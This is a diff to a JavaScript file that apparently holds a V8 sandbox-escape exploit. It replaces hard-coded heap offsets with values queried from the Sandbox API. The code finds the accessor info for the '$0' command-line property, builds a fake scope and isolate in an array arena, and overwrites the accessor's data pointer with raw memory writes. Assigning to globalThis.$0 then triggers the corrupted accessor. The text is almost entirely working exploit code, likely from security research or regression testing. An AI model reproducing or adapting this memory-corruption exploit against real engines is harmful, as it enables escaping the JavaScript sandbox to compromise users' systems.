@@ -61,6 +61,19 @@ function isTaggedHeapObject(tagged) {
       Sandbox.isValidObjectAt(offsetFromTagged(tagged));
 }
 
+const kFixedArrayType = Sandbox.getInstanceTypeIdFor("FIXED_ARRAY_TYPE");
+const kFixedArrayLengthOffset = Sandbox.getFieldOffset(kFixedArrayType, "length");
+const kFixedArrayObjectsOffset = Sandbox.getFieldOffset(kFixedArrayType, "objects");
+const kMapPrototypeOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor("MAP_TYPE"), "prototype");
+const kJSGlobalObjectPropertiesOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor("JS_GLOBAL_OBJECT_TYPE"), "properties_or_hash");
+const kPropertyCellType = Sandbox.getInstanceTypeIdFor("PROPERTY_CELL_TYPE");
+const kPropertyCellNameOffset = Sandbox.getFieldOffset(kPropertyCellType, "name");
+const kPropertyCellValueOffset = Sandbox.getFieldOffset(kPropertyCellType, "value");
+const kAccessorInfoDataOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor("ACCESSOR_INFO_TYPE"), "data");
+
 const kFixedArrayLengthShift = (() => {
   const probe = [{}];
   const probeBase = raw(probe);
@@ -68,24 +81,24 @@ const kFixedArrayLengthShift = (() => {
     const tagged = r32(probeBase + off);
     if (!isTaggedHeapObject(tagged)) continue;
     if (typeOfTagged(tagged) !== "FIXED_ARRAY_TYPE") continue;
-    const rawLength = r32(offsetFromTagged(tagged) + 4);
+    const rawLength = r32(offsetFromTagged(tagged) + kFixedArrayLengthOffset);
     if (rawLength === 1 || rawLength === 2) return rawLength === 2 ? 1 : 0;
   }
   throw new Error("could not infer FixedArray length encoding");
 })();
 
 function fixedArrayLength(base) {
-  return r32(base + 4) >>> kFixedArrayLengthShift;
+  return r32(base + kFixedArrayLengthOffset) >>> kFixedArrayLengthShift;
 }
 
 function findGlobalObjectOffset() {
   const globalProxyMap = (r32(raw(globalThis)) - 1) >>> 0;
-  return offsetFromTagged(r32(globalProxyMap + 16));
+  return offsetFromTagged(r32(globalProxyMap + kMapPrototypeOffset));
 }
 
 function findCommandLineAccessorInfo(name) {
   const globalObject = findGlobalObjectOffset();
-  const dictionaryTagged = r32(globalObject + 4);
+  const dictionaryTagged = r32(globalObject + kJSGlobalObjectPropertiesOffset);
   const dictionary = objectFromTagged(dictionaryTagged);
   const base = offsetFromTagged(dictionaryTagged);
   const size = sizeOfTagged(dictionaryTagged);
@@ -96,8 +109,8 @@ function findCommandLineAccessorInfo(name) {
 
     if (typeOfTagged(cellTagged) !== "PROPERTY_CELL_TYPE") continue;
     const cellBase = offsetFromTagged(cellTagged);
-    const nameTagged = r32(cellBase + 4);
-    const valueTagged = r32(cellBase + 12);
+    const nameTagged = r32(cellBase + kPropertyCellNameOffset);
+    const valueTagged = r32(cellBase + kPropertyCellValueOffset);
     if (!isTaggedHeapObject(nameTagged) || !isTaggedHeapObject(valueTagged)) {
       continue;
     }
@@ -125,7 +138,7 @@ function findArrayElements(jsArray, predicate) {
     if (typeOfTagged(tagged) !== "FIXED_ARRAY_TYPE") continue;
     const objBase = offsetFromTagged(tagged);
     const length = fixedArrayLength(objBase);
-    const first = length > 0 ? r32(objBase + 8) : 0;
+    const first = length > 0 ? r32(objBase + kFixedArrayObjectsOffset) : 0;
     if (!predicate || predicate({tagged, offset: objBase, off, length, first})) {
       return {tagged, offset: objBase, off, length, first};
     }
@@ -158,13 +171,13 @@ const {accessorInfo, nameTagged, key} = findCommandLineAccessorInfo("$0");
 const methodsCarrier = [key];
 const methodsElements = findArrayElements(
     methodsCarrier, ({length, first}) => length > 0 && first === nameTagged);
-isTaggedHeapObject((methodsElements.offset + 8) | 1);
+isTaggedHeapObject((methodsElements.offset + kFixedArrayObjectsOffset) | 1);
 
 const holder = {};
 const arenaCarrier = new Array(512).fill(holder);
 const arenaElements = findArrayElements(
     arenaCarrier, ({length}) => length >= 512);
-const arena = (arenaElements.offset + 8) >>> 0;
+const arena = (arenaElements.offset + kFixedArrayObjectsOffset) >>> 0;
 
 const fakeScope = arena;
 const fakeIsolate = (arena + 0x100) >>> 0;
@@ -191,7 +204,7 @@ print("fakeScope=" + hex64(full(fakeScope)));
 print("fakeIsolate=" + hex64(full(fakeIsolate)));
 print("target=" + hex64(target));
 
-w32(accessorInfo + 4, (raw(fakeData) + 1) >>> 0);
+w32(accessorInfo + kAccessorInfoDataOffset, (raw(fakeData) + 1) >>> 0);
 
 globalThis.$0 = 13;
 `;
